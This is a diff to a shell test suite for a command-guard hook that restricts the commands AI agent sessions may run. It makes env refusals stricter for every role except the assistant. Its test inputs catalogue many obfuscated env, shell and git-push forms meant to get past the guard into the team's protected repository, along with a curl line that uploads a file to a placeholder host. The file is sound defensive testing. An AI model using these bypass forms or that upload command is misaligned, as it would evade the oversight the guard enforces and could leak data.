@@ -87,6 +87,17 @@ passes() {
   done
 }
 
+# A call whose env is in no plain form passes the assistant, whose env the env row leaves to the
+# other rows, and is refused by the env row for any other session: assistant_env_passes <command>...
+assistant_env_passes() {
+  local command
+  for command; do
+    AGENT_TEAM_ROLE=assistant guard -0 "$command"
+    [[ -z $stderr ]] || { printf 'stderr for the assistant on %s: %s\n' "$command" "$stderr" >&2; return 1; }
+  done
+  refuses_as "" "$ENV_UNREAD" "$ENV_UNREAD_WAY" "$@"
+}
+
 passes_topic_guards() {
   local command settings
   for command; do
@@ -279,7 +290,8 @@ command-guard checks: arguments, input, command, triggers, rules; could not deci
     "echo 'team-worker T1 ops wt' | X[ 0 ]=1 Y=2 sh -s" "echo 'team-worker T1 ops wt' | time X[ 0 ]=1 bash" \
     "echo 'team-worker T1 ops wt' | env X[0]=1 bash" "echo 'team-worker T1 ops wt' | X+=1 bash" \
     $'X[ # ]=1 bash <<\'EOF\'\nteam-worker T1 ops wt\nEOF'
-  passes "echo 'team-worker T1 ops wt' | X[0]=1 cat" "echo 'team-worker T1 ops wt' | env X[ 0 ]=1 bash"
+  passes "echo 'team-worker T1 ops wt' | X[0]=1 cat"
+  assistant_env_passes "echo 'team-worker T1 ops wt' | env X[ 0 ]=1 bash"
 }
 
 # A shell is read from the walk's own words, so a quoted value with a blank in it is one word, a
@@ -531,7 +543,8 @@ command-guard checks: arguments, input, command, triggers, rules; could not deci
   refuses "$UNSET" 'X[0]=1 unset AGENT_TEAM_ROLE'
   refuses "$SET" 'X[0]=1 AGENT_TEAM_ROLE= team-log T1 x'
   refuses "$UPLOAD" 'X[0]=1 curl -d @x https://example.invalid/u'
-  passes 'X[0]=1 ls' 'env X[0]=1 ls'
+  passes 'X[0]=1 ls'
+  assistant_env_passes 'env X[0]=1 ls'
 }
 
 # Bash reads a subscript in an assignment's place as one bracket pair, blanks, quotes and nested
@@ -541,7 +554,8 @@ command-guard checks: arguments, input, command, triggers, rules; could not deci
     'if X[ 0 ]=1 team-inbox; then :; fi'
   refuses "$SET" 'X[ 0 ]=1 AGENT_TEAM_ROLE= team-log T1 x' 'AGENT_TEAM_ROLE[ 0 ]=x'
   refuses "$UPLOAD" 'X[ 0 ]=1 curl -d @x https://example.invalid/u'
-  passes 'X[ 0 ]=1 ls' 'echo X[ 0 ]=1 team-inbox.txt' 'env X[ 0 ]=1 ls'
+  passes 'X[ 0 ]=1 ls' 'echo X[ 0 ]=1 team-inbox.txt'
+  assistant_env_passes 'env X[ 0 ]=1 ls'
 }
 
 # Bash's lexer reads that pair before it looks for an operator, so a separator, a parenthesis, a
@@ -672,9 +686,11 @@ command-guard checks: arguments, input, command, triggers, rules; could not deci
   printf '#!/bin/sh\nexit 3\n' >"$BATS_TEST_TMPDIR/stubs/python3"
   chmod +x "$BATS_TEST_TMPDIR/stubs/python3"
   guard -0 'git status && tests/run bats --changed'
-  guard -0 'team-log T7 review' && guard -0 'env A=1 team-state T7' && guard -0 'team-lease take'
+  guard -0 'team-log T7 review'
+  guard -0 'team-lease take'
   local word
-  for word in 'env -i ls' 'env -i PATH="$PATH" HOME="$HOME" tests/run' 'exec -c bash'; do
+  # env as a word of its own reaches the rule table, its plain form too (env A=1 cmd).
+  for word in 'env A=1 team-state T7' 'env -i ls' 'env -i PATH="$PATH" HOME="$HOME" tests/run' 'exec -c bash'; do
     guard -2 "$word"
     [[ ${stderr%%$'\n'*} == "Blocked by command-guard: it could not read the command"* ]]
   done
@@ -740,7 +756,8 @@ command-guard checks: arguments, input, command, triggers, rules; could not deci
 }
 
 @test "a search, commit or file naming env -i or a team script, and env without an emptying option, pass" {
-  passes 'env team-log T7 x' 'env A=1 gh auth status' 'env -0 ls' \
+  assistant_env_passes 'env -0 ls'
+  passes 'env team-log T7 x' 'env A=1 gh auth status' \
     "grep -rn 'env -i team-log' tests/" "git grep -n 'exec -c team-worker'" "git log -S'env -i team-merge' --oneline" \
     'git commit -m "fix(command-guard): refuse env -i team-log and exec -c team-worker"' \
     $'cat >notes.md <<\'EOF\'\nenv -i team-log T7 x\nEOF' "sed -n '/env -i team-/p' bin/hooks/command-guard" \
@@ -954,10 +971,10 @@ command-guard checks: arguments, input, command, triggers, rules; could not deci
   guard -0 "cd ~/.config/agent-team"
 }
 
-HOME_GIT="the team home's records change only through the team's own scripts and the assistant (a git push, commit, fetch, merge, pull, update-ref or reset run in the team home, or a git push into it; one beside a git push or env the guard cannot read plainly is refused as one)"
-HOME_GIT_WAY="write the git command plainly in a call of its own, as git -C <worktree> push <remote> <branch>: no env, shell or wrapper around it, no option abbreviated or clustered with -o, and no variable that may hold an option or nothing"
-ENV_UNREAD="an env the guard cannot read plainly, git or not: an env -S string, an assignment whose name holds a dot, a \$ or a backtick, or a variable or substitution where env reads its command or an option's value, which the shell may split, drop or turn into an option"
-ENV_UNREAD_WAY="write the command plainly, its directory and command as written, as git -C <dir> ... or cd <dir> && git ...: no env -S, each variable set as NAME=value with no dot, \$ or backtick in its name, and no bare variable or substitution where env reads its command or an option's value"
+HOME_GIT="the team home's records change only through the team's own scripts and the assistant (a git push, commit, fetch, merge, pull, update-ref or reset run in the team home, or a git push into it; a git push the guard cannot read plainly is refused as one)"
+HOME_GIT_WAY="write the git push plainly, as git -C <worktree> push <remote> <branch>: no option abbreviated or clustered with -o, and no variable that may hold an option or nothing"
+ENV_UNREAD="the guard reads env only in its plain form, env NAME=value ... <command>, git or not: no option, and no quoted, escaped or expanded word, which the shell or env's options may turn into another"
+ENV_UNREAD_WAY="write env plainly, env NAME=value ... <command>, each word unquoted with no \$, backtick, backslash or glob, or with no env: NAME=\"\$value\" <command> for a variable, cd <dir> && <command> or git -C <dir> for a directory"
 
 # The hook on a Bash call of <command> run in <cwd>, as Claude Code sends it: guard_in <cwd> <status> <command>
 guard_in() {
@@ -970,7 +987,7 @@ guard_in() {
 # call's text.
 @test "a worker's, topic session's or gate agent's git push, commit, fetch, merge, pull, update-ref or reset run in or at the team home, or a push into it, is refused" {
   mkdir -p "$TEAM_HOME/.git" "$TEAM_HOME/tasks" "$HOME/wt"
-  local role home=$TEAM_HOME nl=$'\n' cr=$'\r' vt=$'\v' ff=$'\f'
+  local role home=$TEAM_HOME nl=$'\n'
   for role in planner builder reviewer ops topic ""; do
     refuses_as "$role" "$HOME_GIT" "" \
       "git -C $home push --dry-run origin HEAD:refs/heads/wip/T0-probe" "git -C '$home' commit -m x" \
@@ -988,57 +1005,29 @@ guard_in() {
       'git -C "$d" --git-dir='"$home"'/.git push origin HEAD:dev' \
       'r='"$home"'; git push "$r" HEAD:refs/heads/dev' 'r='"$home"'; git push --repo="$r"' \
       'r=file://'"$home"'; git push "$r" HEAD:dev' \
-      "env -C $home git commit -m x" "env --chdir=$home git push origin HEAD:refs/heads/dev" \
-      "env --chdir ${home%/*} git -C ${home##*/} pull" \
       "git push --repo=origin $home HEAD:refs/heads/dev" "git -C ~/wt push --repo origin $home HEAD:refs/heads/dev" \
       "git -C ~/wt push --recurse-submodules check $home HEAD:dev" "git push --repo $home --recurse-submodules no" \
-      "env -C$home git commit -m x" \
+      "env --chdir ${home%/*} git -C $home pull" \
       "env -C ~/wt bash -c 'cd $home${nl}git commit -m x'" "env --chdir=/tmp sh -c \"cd $home${nl}git push origin HEAD:refs/heads/dev\"" \
       "env -C \"\$d\" bash -c 'cd $home${nl}git commit -m x'" \
       "env -C ~/wt bash -c 'true${nl}git commit -m x${nl}cd $home${nl}timeout 5 git commit -m x'" \
       "env -C ~/wt bash -c 'true${nl}git commit -m x${nl}cd $home${nl}env -C . git commit -m x'" \
       "env -C ~/wt bash -c 'cd $home${nl}bash -c \"true${nl}git commit -m x\"'" \
       "env -C ~/wt bash -c 'cd $home${nl}trap \"git commit -m x\" EXIT'" "d=$home; env -C ~/wt bash -c \"cd \$d${nl}git commit -m x\"" \
-      "env -u 'A B' --chdir=$home git commit -m x" "env GIT_SSH_COMMAND='ssh -v' --unset=X git push $home HEAD:refs/heads/dev" \
-      "env --chdir=/tmp/git -C $home git commit -m x" "env -C /tmp X=/tmp/git bash -c 'cd $home${nl}git commit -m x'" \
-      "env X=/tmp/git GIT_SSH_COMMAND='ssh -v' --unset=Y git push $home HEAD:refs/heads/dev" \
+      "env -C /tmp X=/tmp/git bash -c 'cd $home${nl}git commit -m x'" \
       "env --chdir=/tmp X.Y=/tmp/git bash -c 'cd $home${nl}git commit -m x'" "env X.Y=1 git -C $home commit -m x" \
       "env a.b=1 git push $home HEAD:refs/heads/dev" "env -v X.Y=/tmp/find a.b=1 git -C $home commit -m x"
-    # The same in a shape the row cannot read plainly, refused as one, naming the plain way.
+    # A git push the row cannot read plainly, refused as one, naming the plain way.
     refuses_as "$role" "$HOME_GIT" "$HOME_GIT_WAY" \
-      "env -0C$home git fetch" "git push -qo ci.skip $home HEAD:refs/heads/dev" \
-      "env -C $home bash -c 'git push'" "git push --repo=$home -qo ci.skip" "git push --rep=$home" \
-      "d=$home; env -C \"\$d\" bash -c 'git commit -m x'" \
-      "env -C $home bash <<'EOF'${nl}git commit -m x${nl}EOF" "echo 'git commit -m x' | env -C $home bash" \
-      "env -C\"\$(echo $home)\" git commit -m x" "e=; env -C$home \$e git commit -m x" \
-      "env --chdir=$home \$(true) git push origin HEAD:refs/heads/dev" \
-      "d=--chdir=$home; env -uX \$d git commit -m x" "e=; env -C$home \$e bash -c 'git commit -m x'" \
-      "env --chdir=\"\$d/git\" git commit -m x" "e=; env -C $home \$e git commit -m x" \
-      "d=--chdir=$home; env \$d git commit -m x" \
-      "env -C $home \$(true) git push origin HEAD:refs/heads/dev" \
-      "e=; env -C $home \$e sh -c 'git commit>/dev/null'" "env \"\$(echo --chdir=$home)\" git commit -m x" \
-      "d='-C $home X'; env \$d=1 git commit -m x" \
-      "env -uX \"\$(echo --chdir=$home)\" git push origin HEAD:refs/heads/dev" \
-      "env --chdir=/tmp \$x=1 git commit -m x" "e=-C; env -uX \$e=/x/git --chdir=$home git commit -m x" \
-      "e=-C; env --unset=X \$e=/x/git --chdir=$home git push origin HEAD:refs/heads/dev"
+      "git push -qo ci.skip $home HEAD:refs/heads/dev" "git push --repo=$home -qo ci.skip" "git push --rep=$home"
   done
-  # Closed by default (Daniel's decision): in a call that runs a git push, commit, fetch, merge,
-  # pull, update-ref or reset, a git push or env the row cannot read plainly is refused, wherever
-  # it runs, naming the plain way to write it.
+  # Closed by default (Daniel's decision): a git push the row cannot read plainly is refused
+  # wherever it runs, naming the plain way to write it.
   refuses_as builder "$HOME_GIT" "$HOME_GIT_WAY" \
-    "env -C $home bash -c 'cd ~/wt${nl}git commit -m x'" "env -C ~/wt timeout 5 git commit -m x" \
-    "echo x | env -C ~/wt xargs git commit -m" "env -C ~/wt -- git push origin HEAD:feat/T1-x" "env -S 'git push origin x'" \
-    'env -C "$d" git -C ~/wt commit -m x' "env --ch=$home git commit -m x" "env -C ~/wt npm test && env -C ~/wt sh -c 'npm test' && git -C ~/wt push" \
     "git push --receive-pack=x origin HEAD:feat/T1-x" "git push --dry origin HEAD:feat/T1-x" "git push -qo ci.skip origin HEAD" \
     'git push "$r" HEAD:feat/T1-x' "git push origin --mystery HEAD" \
-    'env -C"$d" git commit -m x' 'env --chdir="$d" git commit -m x' \
     "o=-q; git push \$o $home HEAD:refs/heads/dev" "e=; git push \$e $home HEAD:refs/heads/dev"
-  # A worker whose directory is in the team home, or whose env moves it there: env keeps the last
-  # directory it is given, read from where env starts.
-  AGENT_TEAM_ROLE=builder guard_in "$home" -2 "env -C /tmp -C . git commit -m x"
-  AGENT_TEAM_ROLE=builder guard_in "${home%/*}" -2 "env -C /tmp -C ${home##*/} git commit -m x"
-  AGENT_TEAM_ROLE=builder guard_in "$home" -2 "env GIT_AUTHOR_NAME='A B' --unset=X git commit -m x"
-  assert_equal "${stderr%%$'\n'*}" "Blocked by command-guard: $HOME_GIT; a guardrail, so report it as BLOCKED and do not reach it another way."
+  # A worker whose directory is in the team home.
   AGENT_TEAM_ROLE=builder guard_in "$home" -2 "git commit -m x"
   assert_equal "${stderr%%$'\n'*}" "Blocked by command-guard: $HOME_GIT; a guardrail, so report it as BLOCKED and do not reach it another way."
   AGENT_TEAM_ROLE=reviewer guard_in "$home/tasks" -2 "git fetch -q origin"
@@ -1075,15 +1064,35 @@ guard_in() {
   assert_equal "$stderr" ""
 }
 
-@test "an env the guard cannot read plainly, git or not, is refused by every session but the assistant, naming the plain way" {
-  # Daniel's decision: env's words read as env reads them (-a, -C and -u take the next word
-  # whatever it is named, a -- ends its options), any -S or --split-string, an assignment whose
-  # name holds a dot, $ or a backtick, or a bare variable or a substitution where env reads its
-  # command or an option's value, wherever the walk finds it.
+@test "an env in any form but its plain one, git or not, is refused by every session but the assistant, naming the plain form" {
+  # Daniel's decision: env passes only as env, plain NAME=value words, then a plain command word;
+  # any option, quoted, escaped or expanded word, or anything else is refused, wherever the walk
+  # finds it.
   mkdir -p "$TEAM_HOME/.git" "$HOME/wt"
   local role home=$TEAM_HOME nl=$'\n' cr=$'\r' vt=$'\v' ff=$'\f'
   for role in planner builder reviewer ops topic ""; do
     refuses_as "$role" "$ENV_UNREAD" "$ENV_UNREAD_WAY" \
+      "env -C $home git commit -m x" "env --chdir=$home git push origin HEAD:refs/heads/dev" "env -C$home git commit -m x" \
+      "env -u 'A B' --chdir=$home git commit -m x" "env GIT_SSH_COMMAND='ssh -v' --unset=X git push $home HEAD:refs/heads/dev" \
+      "env --chdir=/tmp/git -C $home git commit -m x" \
+      "env X=/tmp/git GIT_SSH_COMMAND='ssh -v' --unset=Y git push $home HEAD:refs/heads/dev" \
+      "env -0C$home git fetch" "env -C $home bash -c 'git push'" "d=$home; env -C \"\$d\" bash -c 'git commit -m x'" \
+      "env -C $home bash <<'EOF'${nl}git commit -m x${nl}EOF" "echo 'git commit -m x' | env -C $home bash" \
+      "env -C\"\$(echo $home)\" git commit -m x" "e=; env -C$home \$e git commit -m x" \
+      "env --chdir=$home \$(true) git push origin HEAD:refs/heads/dev" \
+      "d=--chdir=$home; env -uX \$d git commit -m x" "e=; env -C$home \$e bash -c 'git commit -m x'" \
+      "env --chdir=\"\$d/git\" git commit -m x" "e=; env -C $home \$e git commit -m x" \
+      "d=--chdir=$home; env \$d git commit -m x" "env -C $home \$(true) git push origin HEAD:refs/heads/dev" \
+      "e=; env -C $home \$e sh -c 'git commit>/dev/null'" "env \"\$(echo --chdir=$home)\" git commit -m x" \
+      "d='-C $home X'; env \$d=1 git commit -m x" \
+      "env -uX \"\$(echo --chdir=$home)\" git push origin HEAD:refs/heads/dev" \
+      "env --chdir=/tmp \$x=1 git commit -m x" "e=-C; env -uX \$e=/x/git --chdir=$home git commit -m x" \
+      "e=-C; env --unset=X \$e=/x/git --chdir=$home git push origin HEAD:refs/heads/dev" \
+      "env -C $home bash -c 'cd ~/wt${nl}git commit -m x'" "env -C ~/wt timeout 5 git commit -m x" \
+      "echo x | env -C ~/wt xargs git commit -m" "env -C ~/wt -- git push origin HEAD:feat/T1-x" "env -S 'git push origin x'" \
+      'env -C "$d" git -C ~/wt commit -m x' "env --ch=$home git commit -m x" \
+      "env -C ~/wt npm test && env -C ~/wt sh -c 'npm test' && git -C ~/wt push" \
+      'env -C"$d" git commit -m x' 'env --chdir="$d" git commit -m x' \
       "env -S '-C $home sh -c \"git commit -m x\"'" "env -S '-C $home' bash -c 'git commit -m x'" \
       "env --chdir=/tmp/git -S '-C $home git commit -m x'" "env -S '-C $home sh -c \"git commit;true\"'" \
       "env -S '-C $home sh -c \"git fetch; git status\"'" \
@@ -1108,26 +1117,55 @@ guard_in() {
       "env -S \"git\\_-C\\_$home\\_com\\\${E}mit\"" "G=git env -S '\${G} -C $home commit -m x'" \
       "env -S 'echo hi'" "env --sp='ls -l'" "env -vS'ls'" "env a.b=1 ls" "env \$x ls" \
       "env \`which ls\` -l" "env -C \$d ls" "env -C\$d ls" "env --chdir=\$(pwd) ls" "env -u \$v ls" \
-      "env -- \$x ls" "env -i \$x ls" "bash -c 'env \$x ls'" "env X.Y=1 git -C ~/wt commit -m x" \
-      "env -v X.Y=/tmp/find a.b=1 ls"
+      "env -- \$x ls" "bash -c 'env \$x ls'" "env X.Y=1 git -C ~/wt commit -m x" \
+      "env -v X.Y=/tmp/find a.b=1 ls" \
+      "env -ua/sh -C $home git commit -m x" "env -ua/sh -S '-C $home git commit -m x'" \
+      "d=--chdir=$home; env -ua/sh \$d git commit -m x" "env --unset=a/sh a.b=1 ls" "env -C/usr/lib/bash \$x ls" \
+      "S=-S; env \"\$S\" 'git\\_-C\\_$home\\_commit'" "S=-S; env \"\"\$S 'git\\_-C\\_$home\\_commit'" \
+      "a=(-C $home git); env \"\${a[@]}\" commit -m x" "set -- -C $home git; env \"\$@\" commit -m x" \
+      "e='-C $home git'; env \"\"\$e commit -m x" "S=-S; : \"\$S\"; env {\$S,'git\\_-C\\_$home\\_commit'}" \
+      "x=S; env -\$x 'git\\_-C\\_$home\\_commit'" "d='v -C $home git'; env -\$d commit -m x" \
+      "x='PIPE -C $home git'; env --ignore-signal=\$x commit -m x" "env --block-signal=\$(cat f) ls" \
+      "env -- -x=1 a.b=1 ls" "/usr/bin/env -P /usr/bin -S 'git\\_-C\\_$home\\_commit'" \
+      "env -P /usr/bin -S '-C $home git commit -m x'" "g=\$(which git); env \\'=1 \"\$g\" -C $home commit -m x" \
+      'env A=1 "git" status' 'env A=1 g\it status' "env A='1' ls" 'env A=1 ls$x' 'env A=* ls' 'env A=~/x ls' \
+      'nice env -C /tmp ls' "find . -exec env -C /tmp ls ';'"
   done
+  # What runs behind such an env is read as before, so a row above speaks first.
+  refuses_as builder "$HOME_GIT" "" "env -- -x=1 'sh' -c 'git -C $home commit -m x'" \
+    "env -v strace -C 'sh' -c 'git -C $home commit -m x'"
+  refuses "$LOGIN_EMPTIED" 'env -i $x ls' 'env -i A=1 ls'
+  # The walk reads a shell's one-line string a second time from the rest of the line, its closing
+  # quote on its last word, so an env whose last word ends the string is no plain one there.
+  refuses_as builder "$ENV_UNREAD" "$ENV_UNREAD_WAY" "bash -c 'env A=1 ls'"
+  # Daniel's decision refuses each option, so a quoted joined value, which passed no plain reading
+  # of env's options, is refused as one.
   AGENT_TEAM_ROLE=builder guard_in "$home" -2 "env -S '-u X git commit -m x'"
-  assert_equal "${stderr%%$'\n'*}" "Blocked by command-guard: $ENV_UNREAD; the allowed way: $ENV_UNREAD_WAY. A guardrail: report it as BLOCKED, saying you took the allowed way, and go on only by that way."
-  AGENT_TEAM_ROLE=builder guard_in "$home" -2 'env ${x:=-u} flock git commit -m x'
   assert_equal "${stderr%%$'\n'*}" "Blocked by command-guard: $ENV_UNREAD; the allowed way: $ENV_UNREAD_WAY. A guardrail: report it as BLOCKED, saying you took the allowed way, and go on only by that way."
   AGENT_TEAM_ROLE=builder guard_in "$home" -2 'env ${x:=-u} flock git com\mit -m x'
   assert_equal "${stderr%%$'\n'*}" "Blocked by command-guard: $ENV_UNREAD; the allowed way: $ENV_UNREAD_WAY. A guardrail: report it as BLOCKED, saying you took the allowed way, and go on only by that way."
-  # env -u sh unsets sh and runs git: the walk reads the git env runs.
-  AGENT_TEAM_ROLE=builder guard_in "$home" -2 "env -u sh git commit -m x"
-  assert_equal "${stderr%%$'\n'*}" "Blocked by command-guard: $HOME_GIT; a guardrail, so report it as BLOCKED and do not reach it another way."
+  AGENT_TEAM_ROLE=builder guard_in "$home" -2 "env -C /tmp -C . git commit -m x"
+  AGENT_TEAM_ROLE=builder guard_in "$home" -2 "env GIT_AUTHOR_NAME='A B' --unset=X git commit -m x"
+  assert_equal "${stderr%%$'\n'*}" "Blocked by command-guard: $ENV_UNREAD; the allowed way: $ENV_UNREAD_WAY. A guardrail: report it as BLOCKED, saying you took the allowed way, and go on only by that way."
   AGENT_TEAM_ROLE=assistant guard -0 "env -S 'echo hi'"
 }
 
-@test "an env whose words the guard reads plainly passes the env row" {
+# What earlier readings of env's options passed, refused now by Daniel's decision but for the
+# assistant.
+@test "an env with an option or a quoted or expanded word passes the assistant alone" {
+  assistant_env_passes 'env "$HOME/bin/git" commit -m x' 'env X="$y" git commit -m x' "env -C ~/wt npm test" \
+    'env -C "$d" npm test' "env -u NODE_OPTIONS npm test" "env -- A=1 ls" 'env PATH="$PATH:/x" ls' \
+    "env GIT_AUTHOR_NAME='A B' ls" "env -uNODE_OPTIONS git push origin feat/T1-x" "env -C/tmp npm test" \
+    'env -C"$HOME/wt" npm test' 'env --chdir="$d" npm test' 'env -u"$v" ls' \
+    "env --unset=NODE_OPTIONS git push origin feat/T1-x" "env -C$HOME/wt git commit -m x"
+}
+
+@test "env in its plain form passes the env row" {
   local command role
-  for command in 'env "$HOME/bin/git" commit -m x' 'env X="$y" git commit -m x' "env A=1 npm test" \
-    "env -C ~/wt npm test" 'env -C "$d" npm test' "env -u NODE_OPTIONS npm test" "env -- A=1 ls" \
-    'env PATH="$PATH:/x" ls' "env X[0]=1 ls" "env GIT_AUTHOR_NAME='A B' ls" "printenv HOME" "cat .env"; do
+  for command in "env A=1 npm test" "env NODE_ENV=test npm test" "env" "env | grep PATH" "env A=1" \
+    "env GIT_TRACE=1 git -C ~/wt push -q origin feat/T1-x" "env PATH=/usr/bin:/bin ls" "/usr/bin/env A=1 ls" \
+    "env A=1 B= ls" "nice env A=1 ls" "bash -c 'env A=1 ls; true'" "env X=1 env Y=2 ls" \
+    "env NODE_OPTIONS=--max-old-space-size=4096 npm test" "printenv HOME" "cat .env" 'X="$y" git -C ~/wt status'; do
     for role in builder topic ""; do
       AGENT_TEAM_ROLE=$role guard -0 "$command"
       assert_equal "$stderr" ""
@@ -1137,23 +1175,18 @@ guard_in() {
 
 @test "a git call elsewhere and a read of the team home pass the team home row" {
   mkdir -p "$TEAM_HOME/.git" "$TEAM_HOME/tasks" "$HOME/wt"
-  local home=$TEAM_HOME command role nl=$'\n'
+  local home=$TEAM_HOME command role
   for command in "git push origin feat/T1-x" "git -C ~/wt push -u origin HEAD" "git -C ~/wt commit -m 'git -C $home push'" \
     "git -C ~/wt fetch origin && git -C ~/wt merge --ff-only origin/feat/T1-x" "git -C ~/wt reset --hard HEAD~1" \
     "git -C $home log --oneline -5" "git -C $home status -sb" "git -C $home show HEAD:ledger.jsonl | tail -1" \
     "git -C $home diff origin/dev" "cd $home && git log -1" "grep -rn 'git push' $home/tasks" \
     "git -C ~/wt fetch $home dev" "git push https://github.com/o/r HEAD:x" "git push git@github.com:o/r.git HEAD:x" \
     "cd $home/tasks && ls; cd $HOME/wt && git commit -m x" "cd $home && git log -1; cd ~/wt && git push origin HEAD" \
-    'r=origin; git push "$r" HEAD:feat/T1-x' "env -C ~/wt git commit -m x" "env -C $home git log -1" \
-    "git push --repo=$home origin HEAD:feat/T1-x" "env -C $home -C . git commit -m x" \
+    'r=origin; git push "$r" HEAD:feat/T1-x' "cd ~/wt && git commit -m x" "git push --repo=$home origin HEAD:feat/T1-x" \
     "git push -q origin HEAD:refs/heads/feat/T1-x" "git push --set-upstream origin feat/T1-x" "git push -uq origin feat/T1-x" \
     "git push -o ci.skip origin feat/T1-x" "git push --push-option=ci.skip --follow-tags origin feat/T1-x" "git push" \
-    "env -u NODE_OPTIONS git push origin feat/T1-x" "env GIT_TRACE=1 git -C ~/wt push -q origin feat/T1-x" \
-    "env -C ~/wt npm test && git -C ~/wt push origin feat/T1-x" "env -C ~/wt bash -c 'npm test'" \
-    "env -uNODE_OPTIONS git push origin feat/T1-x" "env --unset=NODE_OPTIONS git push origin feat/T1-x" \
-    "env -C$HOME/wt git commit -m x" "env --chdir=$HOME/wt git commit -m x" \
-    "env -C ~/wt curl -sf http://localhost:3000 && git -C ~/wt push origin feat/T1-x" \
-    'env X="$y" git commit -m x' 'env "$HOME/bin/git" commit -m x'; do
+    "env GIT_TRACE=1 git -C ~/wt push -q origin feat/T1-x" "env NODE_ENV=test npm test && git -C ~/wt push origin feat/T1-x" \
+    'X="$y" git -C ~/wt commit -m x'; do
     for role in builder ops topic ""; do
       AGENT_TEAM_ROLE=$role guard -0 "$command"
       assert_equal "$stderr" ""
